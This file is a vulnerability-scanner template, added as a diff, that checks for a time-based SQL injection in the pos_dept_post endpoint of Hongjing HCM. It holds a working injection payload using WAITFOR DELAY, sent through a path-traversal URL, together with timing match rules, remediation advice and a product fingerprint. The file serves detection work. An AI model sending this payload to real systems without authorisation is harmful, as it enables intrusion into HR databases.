@@ -1,0 +1,80 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0179
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /templates/attestation/../../pos/roleinfo/pos_dept_post
+    Headers: 'Content-Type: application/x-www-form-urlencoded; charset=UTF-8'
+    PostData: usertable=h00&usernumber=1&i9999=-1';1--+
+    AdditionalParams: ""
+    Remark: 第一步（基线）：把延时/重负载表达式换成常量 1 的同一请求，实测正常耗时
+    ExecuteCondition: ""
+  - Method: POST
+    Url: /templates/attestation/../../pos/roleinfo/pos_dept_post
+    Headers: 'Content-Type: application/x-www-form-urlencoded; charset=UTF-8'
+    PostData: usertable=h00&usernumber=1&i9999=-1';WAITFOR DELAY '0:0:3'--+
+    AdditionalParams: ""
+    Remark: 第二步（注入）：原始载荷（含延时/重负载表达式），耗时显著长于基线即判定
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: time
+    ResponseIndex: 1
+    Target: body
+    Condition: gt_baseline
+    Content: ""
+    Logic: ""
+    DeltaMs: 4000
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 55
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "8.1"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - sqli
+  - info-leak
+  - auth-bypass
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 宏景HCM-pos_dept_post存在SQL注入漏洞
+    Description: |-
+      宏景HCM pos_dept_post对传入的数据没有预编译和充足的校验，导致该接口存在SQL注入漏洞，未授权的攻击者可获取数据库敏感信息。
+      【判定依据（耗时基线）】第二步带延时 payload（`WAITFOR DELAY '0:0:3'`），耗时 ≥ 第一步基线耗时 + 4000ms 即判定。用同一次扫描里**未注入请求的实测耗时**作基线，自适应目标与网络（绝对阈值在慢网络必误报）。
+      目标侧缓存/限流/抖动会干扰；payload 的数据库方言需与目标一致。
+    Solution: 使用参数化查询/预编译语句；对输入做类型与白名单校验；数据库账户最小权限；对接口做频率限制与超时控制（降低重负载注入的影响）。
+    AffectedProducts: 指纹：app="HJSOFT-HCM"
+  en:
+    Name: Hongjing HCM-pos_dept_post SQL Injection Vulnerability
+    Description: |-
+      Hongjing HCM pos_dept_post does not use prepared statements or perform sufficient validation on incoming data, resulting in a SQL injection vulnerability at this endpoint; an unauthorized attacker can obtain sensitive database information.
+      [Judgment basis (timing baseline)] The second step carries a time-delay payload (`WAITFOR DELAY '0:0:3'`); it is judged positive when the elapsed time is ≥ the first-step baseline elapsed time + 4000ms. The measured elapsed time of **non-injected requests in the same scan** is used as the baseline, adapting to the target and the network (a fixed absolute threshold would always cause false positives on slow networks).
+      Target-side caching/rate limiting/jitter can interfere; the payload's database dialect must match the target.
+    Solution: Use parameterized queries/prepared statements; validate input with type checks and whitelists; use least-privilege database accounts; apply rate limiting and timeout control to the endpoint (to reduce the impact of heavy-load injection).
+    AffectedProducts: 'Fingerprint: app="HJSOFT-HCM"'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
